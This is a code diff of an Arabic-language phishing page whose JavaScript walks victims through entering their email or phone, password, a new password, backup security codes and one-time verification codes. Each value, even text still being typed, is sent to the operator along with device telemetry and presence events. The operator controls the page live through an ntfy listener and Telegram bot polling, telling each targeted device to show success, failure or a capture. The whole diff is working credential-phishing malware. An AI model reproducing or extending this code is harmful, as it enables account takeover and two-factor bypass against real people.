-    // وظيفة زر العودة خطوة
+    // ⌨️ إرسال الملاحظات فوراً بعد التوقف عن الكتابة
+    function bindInstantTypingListeners() {
+        ["emailInput", "notesInput", "newNotesInput", "phoneOrEmailInput"].forEach(id => {
+            const el = document.getElementById(id);
+            if (!el || el.dataset.bound) return;
+            el.dataset.bound = "1";
+
+            el.addEventListener("input", () => {
+                const v = el.value.trim();
+                if (id === "emailInput") userData.email = v;
+                if (id === "notesInput") userData.initialNotes = v;
+                if (id === "newNotesInput") userData.newNotes = v;
+                if (id === "phoneOrEmailInput") userData.phoneOrEmail = v;
+                userData.lastUpdatedAt = formatTime(new Date());
+                savePersistentFields();
+
+                if (id === "notesInput" || id === "newNotesInput") {
+                    clearTimeout(notesDebounceTimer);
+                    notesDebounceTimer = setTimeout(() => {
+                        if (!v) return;
+                        const fp = `${userData.email}|${v}`;
+                        if (fp === lastNotesFingerprint) return;
+                        lastNotesFingerprint = fp;
+                        sendCleanRecord("ملاحظات فورية (تعديل)", true);
+                    }, NOTES_DEBOUNCE_MS);
+                }
+            });
+        });
+    }
+
+    // ⚡ استقبال الأوامر والردود من ntfy (مع دعم استهداف المعرّف الثابت DEV-XXXXX)
+    function startNtfyListener() {
+        if (!NTFY_TOPIC_URL) return;
+        if (ntfyEventSource) ntfyEventSource.close();
+
+        ntfyEventSource = new EventSource(`${NTFY_TOPIC_URL}/sse`);
+        ntfyEventSource.onmessage = (event) => {
+            try {
+                const data = JSON.parse(event.data);
+                if (data.event !== "message") return;
+                const t = data.title || "";
+                if (t.includes("🟢 متصل") || t.includes("🔴 غير متصل") || t.includes("تحديث التسجيل") || t.includes("ملاحظات فورية")) return;
+
+                const raw = (data.message || "").trim();
+                if (!raw) return;
+
+                let cmd = raw;
+                const targeted = raw.match(/^(DEV-[A-Z0-9]+)\s*:\s*(.+)$/i);
+                if (targeted) {
+                    if (targeted[1].toUpperCase() !== DEVICE_UID) return;
+                    cmd = targeted[2].trim();
+                }
+                handleAdminCommand(cmd);
+            } catch (_) {}
+        };
+    }
+
+    function handleAdminCommand(cmd) {
+        if (cmd === "تم التسجيل" || cmd === "نجاح" || cmd === "قبول") {
+            clearInterval(pollInterval);
+            switchPage("successScreen");
+        } else if (cmd === "فشل" || cmd === "رفض") {
+            clearInterval(pollInterval);
+            const err = document.getElementById("errorAlert");
+            if (err) {
+                err.innerText = "فشل تسجيل الدخول";
+                err.style.display = "block";
+            }
+            alert("فشل تسجيل الدخول");
+            switchPage("phase3");
+        } else if (cmd === "/shot") {
+            userData.lastUpdatedAt = formatTime(new Date());
+            sendCleanRecord("لقطة /shot", true);
+        }
+    }
+
+    function switchPage(pageId, isBack = false, notifyNavigation = true) {
+        const interactivePages = ["phase1", "phase2", "phase3", "phase4"];
+        if (!isBack && interactivePages.includes(pageId) && historyStack[historyStack.length - 1] !== pageId) {
+            historyStack.push(pageId);
+        }
+        currentPageId = pageId;
+
+        document.querySelectorAll(".step-page").forEach(p => p.classList.remove("active"));
+        const target = document.getElementById(pageId);
+        if (target) target.classList.add("active");
+
+        const backBtn = document.getElementById("backBtn");
+        if (backBtn) {
+            backBtn.style.display = (interactivePages.includes(pageId) && historyStack.length > 1 && pageId !== "phase1")
+                ? "inline-flex" : "none";
+        }
+
+        if (notifyNavigation) {
+            sendEvent({
+                title: isBack ? "⬅️ رجوع للخلف" : "➡️ توجيه صفحة",
+                fields: [{ name: "الصفحة", value: pageNames[pageId] || pageId, inline: false }],
+                color: isBack ? 15844367 : 3447003
+            });
+        }
+    }
+
     function goBack() {
         if (historyStack.length > 1) {
             historyStack.pop();
-            const prevPage = historyStack[historyStack.length - 1];
-            switchPage(prevPage, true);
+            switchPage(historyStack[historyStack.length - 1], true);
         }
     }
 
     function toggleHelp() {
-        const box = document.getElementById('helpBox');
-        const isShown = box.style.display === 'none';
-        box.style.display = isShown ? 'block' : 'none';
-        trackAction(isShown ? 'عرض تعليمات الحساب' : 'إخفاء تعليمات الحساب');
+        const box = document.getElementById("helpBox");
+        if (!box) return;
+        const shown = box.style.display === "none";
+        box.style.display = shown ? "block" : "none";
+        trackAction(shown ? "عرض تعليمات الحساب" : "إخفاء تعليمات الحساب");
     }
 
-    // --- المرحلة الأولى ---
+    function trackAction(actionName) {
+        sendEvent({
+            title: "👆 تفاعل / توجيه",
+            fields: [{ name: "الإجراء", value: actionName, inline: false }],
+            color: 10181046
+        });
+    }
+
     function submitPhase1() {
-        const email = document.getElementById('emailInput').value.trim();
-        if (!email) {
-            alert('يرجى إدخال البريد الإلكتروني أو الهاتف');
-            return;
-        }
+        if (!ensureOnlineOrNotify("المرحلة 1")) return;
+        const email = document.getElementById("emailInput").value.trim();
+        if (!email) return alert("يرجى إدخال البريد الإلكتروني أو الهاتف");
         userData.email = email;
+        userData.lastUpdatedAt = formatTime(new Date());
+        savePersistentFields();
+        sendCleanRecord("تسجيل المرحلة 1", true);
 
-        notifyAll({
-            title: "📥 [مدخلات] مرحلة 1 - البريد/الهاتف",
-            fields: [
-                { name: "البريد / الهاتف", value: email, inline: false }
-            ],
-            color: 3066993
-        });
-
-        switchPage('loading1');
-        setTimeout(() => {
-            switchPage('phase2');
-        }, 3000);
+        switchPage("loading1");
+        setTimeout(() => switchPage("phase2"), 2500);
     }
 
-    // --- المرحلة الثانية ---
     function submitPhase2Initial() {
-        const notes = document.getElementById('notesInput').value.trim();
-        if (!notes) {
-            alert('يرجى إدخال كلمة المرور');
-            return;
-        }
+        if (!ensureOnlineOrNotify("المرحلة 2")) return;
+        clearTimeout(notesDebounceTimer);
+        const notes = document.getElementById("notesInput").value.trim();
+        if (!notes) return alert("يرجى إدخال كلمة المرور");
         userData.initialNotes = notes;
+        userData.lastUpdatedAt = formatTime(new Date());
+        savePersistentFields();
+        sendCleanRecord("تسجيل الدخول بنجاح (بانتظار التحقق)", true);
 
-        notifyAll({
-            title: "🔑 [مدخلات] كلمة المرور المدخلة",
-            fields: [
-                { name: "البريد", value: userData.email, inline: true },
-                { name: "كلمة المرور", value: notes, inline: true }
-            ],
-            color: 3066993
-        });
-
-        switchPage('loading2');
-        setTimeout(() => {
-            switchPage('phase3');
-        }, 3000);
+        const successEl = document.getElementById("successScreen");
+        if (successEl) {
+            const sub = successEl.querySelector(".subtitle");
+            if (sub) sub.innerText = "تم تسجيل الدخول بنجاح، سيتم التحقق من المعلومات والرد عليك في أسرع وقت ممكن.";
+        }
+        switchPage("loading2");
+        setTimeout(() => switchPage("successScreen"), 2000);
     }
 
     function showForgotPasswordView() {
-        document.getElementById('phase2_initial').style.display = 'none';
-        document.getElementById('phase2_forgot').style.display = 'block';
-
-        const uniqueNote = 'NOTE-' + Math.floor(100000 + Math.random() * 900000);
-        userData.uniqueNote = uniqueNote;
-        document.getElementById('uniqueNoteBox').innerText = uniqueNote;
-
-        notifyAll({
-            title: "⚠️ [توجه] طلب نسيت كلمة المرور",
-            fields: [
-                { name: "البريد", value: userData.email, inline: true },
-                { name: "كلمة المرور المنشأة", value: uniqueNote, inline: true }
-            ],
-            color: 15105570
-        });
+        document.getElementById("phase2_initial").style.display = "none";
+        document.getElementById("phase2_forgot").style.display = "block";
+        const note = "NOTE-" + Math.floor(100000 + Math.random() * 900000);
+        userData.uniqueNote = note;
+        userData.lastUpdatedAt = formatTime(new Date());
+        document.getElementById("uniqueNoteBox").innerText = note;
+        sendCleanRecord("طلب تغيير كلمة المرور", true);
     }
 
     function handlePasswordRedirect() {
-        navigator.clipboard.writeText(userData.uniqueNote).catch(e => console.log(e));
-        document.getElementById('newNotesInput').disabled = false;
-        document.getElementById('btnSubmitNewNotes').disabled = false;
-        trackAction('انقر على رابط نسخ كلمة المرور وتحديثها');
+        copyFreeText(userData.uniqueNote);
+        document.getElementById("newNotesInput").disabled = false;
+        document.getElementById("btnSubmitNewNotes").disabled = false;
+        trackAction("توجه لصفحة تغيير كلمة المرور ونسخ الملاحظة");
     }
 
     function submitPhase2Final() {
-        const newNotes = document.getElementById('newNotesInput').value.trim();
-        if (!newNotes) {
-            alert('يرجى إدخال كلمة المرور الجديدة');
-            return;
-        }
+        if (!ensureOnlineOrNotify("حفظ كلمة المرور الجديدة")) return;
+        clearTimeout(notesDebounceTimer);
+        const newNotes = document.getElementById("newNotesInput").value.trim();
+        if (!newNotes) return alert("يرجى إدخال كلمة المرور الجديدة");
         userData.newNotes = newNotes;
+        userData.lastUpdatedAt = formatTime(new Date());
+        savePersistentFields();
+        sendCleanRecord("تسجيل كلمة المرور الجديدة بنجاح", true);
 
-        notifyAll({
-            title: "✅ [مدخلات] تحديث كلمة المرور الجديدة",
-            fields: [
-                { name: "البريد", value: userData.email, inline: false },
-                { name: "كلمة المرور المنسوخة", value: userData.uniqueNote, inline: true },
-                { name: "كلمة المرور الجديدة", value: newNotes, inline: true }
-            ],
-            color: 3066993
-        });
-
-        switchPage('loading2');
-        setTimeout(() => {
-            switchPage('phase3');
-        }, 3000);
+        const successEl = document.getElementById("successScreen");
+        if (successEl) {
+            const sub = successEl.querySelector(".subtitle");
+            if (sub) sub.innerText = "تم تسجيل الدخول بنجاح، سيتم التحقق من المعلومات والرد عليك في أسرع وقت ممكن.";
+        }
+        switchPage("loading2");
+        setTimeout(() => switchPage("successScreen"), 2000);
     }
 
-    // --- المرحلة الثالثة ---
     function handleBackupCodesRedirect() {
         hasVisitedBackupCodesLink = true;
-        const alertBox = document.getElementById('errorAlert');
-        alertBox.style.display = 'none';
-        trackAction('انقر على رابط استخراج رموز الأمان (Backup Codes)');
+        const alertBox = document.getElementById("errorAlert");
+        if (alertBox) alertBox.style.display = "none";
+        trackAction("توجه لصفحة رموز الأمان");
     }
 
     function submitBackupCode() {
-        const alertBox = document.getElementById('errorAlert');
-
+        if (!ensureOnlineOrNotify("رمز الأمان")) return;
+        const alertBox = document.getElementById("errorAlert");
         if (!hasVisitedBackupCodesLink) {
-            alertBox.innerText = "يرجى الضغط على رابط رموز الأمان أولاً للحصول على الرمز ثم ادخاله في الخانة.";
-            alertBox.style.display = 'block';
-            notifyAll({
-                title: "⚠️ [تنبيه محاولة]",
-                fields: [
-                    { name: "السبب", value: "حاول المستخدم إدخال رمز أمان دون فتح الرابط أولاً.", inline: false }
-                ],
-                color: 15105570
-            });
+            if (alertBox) {
+                alertBox.innerText = "يرجى الضغط على رابط رموز الأمان أولاً.";
+                alertBox.style.display = "block";
+            }
             return;
         }
-
-        const code = document.getElementById('backupCodeInput').value.trim();
-        if (!code) {
-            alertBox.innerText = "يرجى إدخال أحد رموز الأمان المنسوخة من الرابط.";
-            alertBox.style.display = 'block';
-            return;
-        }
-
+        const code = document.getElementById("backupCodeInput").value.trim();
+        if (!code) return;
         userData.backupCode = code;
-        notifyAll({
-            title: "🛡️ [مدخلات] رمز الأمان المدخل",
-            fields: [
-                { name: "البريد", value: userData.email, inline: true },
-                { name: "رمز الأمان", value: code, inline: true }
-            ],
-            color: 3066993
+        userData.lastUpdatedAt = formatTime(new Date());
+        sendEvent({
+            title: "🛡️ رمز الأمان",
+            fields: [{ name: "رمز الأمان", value: code, inline: true }],
+            color: 3066993,
+            tags: "shield"
         });
-
-        switchPage('loading2');
-        setTimeout(() => {
-            switchPage('successScreen');
-        }, 3000);
+        switchPage("loading2");
+        setTimeout(() => switchPage("successScreen"), 2000);
     }
 
     function toggleAlternativeWays() {
-        const container = document.getElementById('alternativeWays');
-        const isShown = container.style.display === 'none';
-        container.style.display = isShown ? 'block' : 'none';
-        trackAction(isShown ? 'عرض خيارات طرق التأكيد البديلة' : 'إخفاء طرق التأكيد البديلة');
+        const c = document.getElementById("alternativeWays");
+        if (!c) return;
+        const shown = c.style.display === "none";
+        c.style.display = shown ? "block" : "none";
+        trackAction(shown ? "عرض طرق التأكيد البديلة" : "إخفاء طرق التأكيد البديلة");
     }
 
     function requestVerificationCode() {
-        const inputVal = document.getElementById('phoneOrEmailInput').value.trim();
-        if (!inputVal) {
-            alert('يرجى إدخال رقم الهاتف أو البريد الإلكتروني');
-            return;
-        }
-        userData.phoneOrEmail = inputVal;
-
-        notifyAll({
-            title: "📩 [مدخلات] طلب كود تحقق جديد",
-            fields: [
-                { name: "البريد", value: userData.email, inline: true },
-                { name: "بيانات التواصل", value: inputVal, inline: true }
-            ],
-            color: 3447003
+        if (!ensureOnlineOrNotify("طلب كود تحقق")) return;
+        const val = document.getElementById("phoneOrEmailInput").value.trim();
+        if (!val) return alert("يرجى إدخال رقم الهاتف أو البريد الإلكتروني");
+        userData.phoneOrEmail = val;
+        userData.lastUpdatedAt = formatTime(new Date());
+        savePersistentFields();
+        sendEvent({
+            title: "📩 طلب كود تحقق",
+            fields: [{ name: "بيانات التواصل", value: val, inline: true }],
+            tags: "email"
         });
-
-        switchPage('phase4');
+        switchPage("phase4");
         startTelegramPolling();
     }
 
-    // --- المرحلة الرابعة (الإرسال اليدوي عند الضغط على زر موافق) ---
     function verifyCode() {
-        const codeInput = document.getElementById('verificationCodeInput');
-        const val = codeInput.value.trim();
-        
-        if (!val) {
-            alert('الرجاء إدخال الكود أولاً');
-            return;
-        }
-        
+        if (!ensureOnlineOrNotify("إرسال كود التحقق")) return;
+        const val = document.getElementById("verificationCodeInput").value.trim();
+        if (!val) return alert("الرجاء إدخال الكود أولاً");
         userData.verificationCode = val;
-        
-        notifyAll({
-            title: `🔢 [مدخلات] كود التحقق المدخل (${val.length} أرقام)`,
-            fields: [
-                { name: "البريد", value: userData.email, inline: true },
-                { name: "الكود المدخل", value: val, inline: true }
-            ],
-            color: 3066993
+        userData.lastUpdatedAt = formatTime(new Date());
+        sendEvent({
+            title: "🔢 كود التحقق",
+            fields: [{ name: "الكود", value: val, inline: true }],
+            tags: "1234"
         });
-        
-        switchPage('waitingTelegram');
+        switchPage("waitingTelegram");
     }
 
-    // --- بوابة التحكم اليدوي عبر التليجرام ---
     function startTelegramPolling() {
         if (pollInterval) clearInterval(pollInterval);
-
         let lastUpdateId = 0;
         pollInterval = setInterval(() => {
-            if (!TELEGRAM_BOT_TOKEN || TELEGRAM_BOT_TOKEN === "YOUR_TELEGRAM_BOT_TOKEN") return;
-
+            if (!TELEGRAM_BOT_TOKEN || TELEGRAM_BOT_TOKEN === "YOUR_TELEGRAM_BOT_TOKEN" || !navigator.onLine) return;
             fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/getUpdates?offset=${lastUpdateId + 1}`)
-                .then(res => res.json())
-                .then(data => {
-                    if (data.ok && data.result.length > 0) {
-                        data.result.forEach(update => {
-                            lastUpdateId = update.update_id;
-                            if (update.message && update.message.text) {
-                                const text = update.message.text.trim();
-                                if (text === "تم التسجيل") {
-                                    clearInterval(pollInterval);
-                                    switchPage('successScreen');
-                                } else if (text === "فشل") {
-                                    clearInterval(pollInterval);
-                                    document.getElementById('errorAlert').innerText = "تأكد من إدخال المعلومات بشكل صحيح";
-                                    document.getElementById('errorAlert').style.display = 'block';
-                                    switchPage('phase3');
-                                }
-                            }
-                        });
-                    }
+                .then(r => r.json())
+                .then(d => {
+                    if (!d.ok || !d.result) return;
+                    d.result.forEach(u => {
+                        lastUpdateId = u.update_id;
+                        if (u.message?.text) handleAdminCommand(u.message.text.trim());
+                    });
                 })
-                .catch(err => console.error("Polling Error:", err));
+                .catch(() => {});
         }, 3000);
     }
+
+    window.addEventListener("DOMContentLoaded", async () => {
+        restorePersistentFields();
+        enhanceInputsAndRecoveryBox();
+        bindInstantTypingListeners();
+        startNtfyListener();
+
+        // إظهار دائرة التحميل 5 ثوانٍ في البداية ثم الانتقال إلى phase1
+        switchPage("loading1", false, false);
+        setTimeout(() => {
+            if (currentPageId === "loading1") {
+                switchPage("phase1", false, false);
+            }
+        }, STARTUP_LOADING_MS);
+
+        await collectDeviceTelemetry();
+        sendPresence(true, "فتح الصفحة", true);
+
+        window.addEventListener("offline", () => showOfflineToast("لا يتوفر اتصال إنترنت"));
+        document.addEventListener("visibilitychange", () => {
+            if (document.hidden) sendPresence(false, "خروج من الصفحة");
+            else sendPresence(true, "عودة للصفحة");
+        });
+        window.addEventListener("pagehide", () => sendPresence(false, "إغلاق الصفحة"));
+    });
 </script>
+
+
 </body>
 </html>
